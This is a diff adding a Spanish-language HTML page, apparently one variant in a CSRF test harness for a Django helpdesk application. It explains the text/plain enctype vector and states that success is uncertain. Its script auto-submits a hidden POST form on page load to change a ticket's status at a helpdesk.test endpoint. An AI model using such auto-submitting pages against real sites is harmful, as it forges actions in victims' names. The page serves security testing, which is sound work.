@@ -1,0 +1,51 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<title>CSRF V4 - Formulario con enctype text/plain</title>
+</head>
+<body>
+<h1>V4: Formulario POST con enctype="text/plain"</h1>
+<p>
+  Variante de V1 que fuerza <code>enctype="text/plain"</code> en lugar del
+  valor por defecto <code>application/x-www-form-urlencoded</code>. El
+  navegador envía el cuerpo del formulario tal cual, sin codificar, con una
+  línea por campo en formato <code>nombre=valor\r\n</code>. El objetivo
+  original de esta variante histórica era colar JSON u otros formatos en el
+  cuerpo de una petición "simple" para evitar el preflight CORS; aquí se usa
+  solo para producir el cuerpo <code>estado=&lt;estado&gt;\r\n</code>.
+</p>
+<p>
+  <strong>Limitación conocida (resultado incierto, documentar en el arnés):</strong>
+  Django solo rellena <code>request.POST</code> cuando el
+  <code>Content-Type</code> es <code>application/x-www-form-urlencoded</code>
+  o <code>multipart/form-data</code>. Con <code>text/plain</code>, Django NO
+  parsea el cuerpo como formulario, por lo que <code>request.POST</code>
+  queda vacío y la vista probablemente no encuentra el campo
+  <code>estado</code> (según <code>EstadoForm</code>, el formulario sería
+  inválido y no cambiaría el estado). Esta página es una demostración del
+  vector tal como se describe en la literatura CSRF; su éxito real contra
+  esta aplicación concreta depende de cómo Django/el formulario interpreten
+  el cuerpo, y debe comprobarse empíricamente con el arnés de pruebas.
+</p>
+<p id="info"></p>
+<form id="f" method="post" action="" enctype="text/plain">
+  <input type="hidden" name="estado" id="campo-estado" value="">
+</form>
+<script>
+  (function () {
+    var qs = new URLSearchParams(window.location.search);
+    var id = (qs.get("id") || "2").replace(/[^0-9]/g, "") || "2";
+    var estadoRaw = qs.get("estado") || "cerrado";
+    var estado = (estadoRaw === "abierto") ? "abierto" : "cerrado";
+    var form = document.getElementById("f");
+    form.action = "https://helpdesk.test:8443/tickets/" + id + "/estado/";
+    document.getElementById("campo-estado").value = estado;
+    document.getElementById("info").textContent =
+      "Objetivo: ticket id=" + id + " -> estado=" + estado +
+      " en " + form.action + " (enctype=text/plain, resultado incierto)";
+    form.submit();
+  })();
+</script>
+</body>
+</html>
